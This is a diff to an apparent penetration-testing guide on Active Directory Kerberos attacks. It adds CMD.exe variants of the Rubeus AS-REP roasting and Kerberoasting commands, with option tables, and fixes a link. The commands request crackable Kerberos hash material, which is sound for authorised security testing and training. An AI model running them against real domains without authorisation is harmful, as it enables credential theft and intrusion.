@@ -14,7 +14,7 @@ Before using the commands in this page, record:
 | `__PASSWORD__` | Password for the account | Credential discovery or authorised password audit |
 | `__USER_LIST_FILE__` | Text file with one candidate username per line | User enumeration results |
 
-**Do not guess `__DOMAIN_FQDN__`.** If the domain is unknown, return to [01 - Discovery and Enumeration: identify the domain when it is unknown](./01-Discovery-and-Enumeration.md#identify-the-domain-when-the-fqdn-is-unknown). A NetBIOS name such as `CORP` is not automatically the DNS domain FQDN.
+**Do not guess `__DOMAIN_FQDN__`.** If the domain is unknown, return to [01 - Discovery and Enumeration: identify the domain when it is unknown](./01-Discovery-and-Enumeration.md#1a-identify-the-domain-when-the-fqdn-is-unknown). A NetBIOS name such as `CORP` is not automatically the DNS domain FQDN.
 
 ## 1. The Kerberos terms you need
 
@@ -105,7 +105,22 @@ When you have an authorised Windows foothold and Rubeus is available:
 .\Rubeus.exe asreproast /user:__USERNAME__ /domain:__DOMAIN_FQDN__ /dc:__DC_HOST__ /format:hashcat
 ~~~
 
-Rubeus options can vary by build. Check `.\Rubeus.exe asreproast` help for the installed version. The Linux Impacket commands above are often more convenient from Kali.
+**CMD.exe alternative**
+
+~~~cmd
+REM Run from the directory containing Rubeus.exe.
+Rubeus.exe asreproast /user:__USERNAME__ /domain:__DOMAIN_FQDN__ /dc:__DC_HOST__ /format:hashcat
+~~~
+
+| Part | Meaning |
+|---|---|
+| `asreproast` | Rubeus action for checking/requesting AS-REP material |
+| `/user` | Selects one candidate domain account |
+| `/domain` | Supplies the DNS domain name |
+| `/dc` | Supplies the Domain Controller hostname |
+| `/format:hashcat` | Requests Hashcat-style output where supported by the build |
+
+Rubeus options can vary by build. Check `Rubeus.exe asreproast` help for the installed version. The Linux Impacket commands above are often more convenient from Kali.
 
 ### Understand the important Impacket options
 
@@ -217,6 +232,19 @@ impacket-GetUserSPNs '__DOMAIN_FQDN__/__USERNAME__' -dc-ip __DC_IP__ -request-us
 # Enumerate/request Kerberoast material for one SPN-bearing account.
 .\Rubeus.exe kerberoast /user:__SPN_ACCOUNT__ /nowrap
 ~~~
+
+**CMD.exe alternative**
+
+~~~cmd
+REM Run from the directory containing Rubeus.exe.
+Rubeus.exe kerberoast /user:__SPN_ACCOUNT__ /nowrap
+~~~
+
+| Part | Meaning |
+|---|---|
+| `kerberoast` | Rubeus action for finding/requesting service-ticket material |
+| `/user` | Selects one SPN-bearing account to target |
+| `/nowrap` | Keeps long ticket output on one line |
 
 Rubeus can also request material for accounts it discovers, depending on the build and options. Check its help and output options. Do not assume every Rubeus build produces identical output.
 
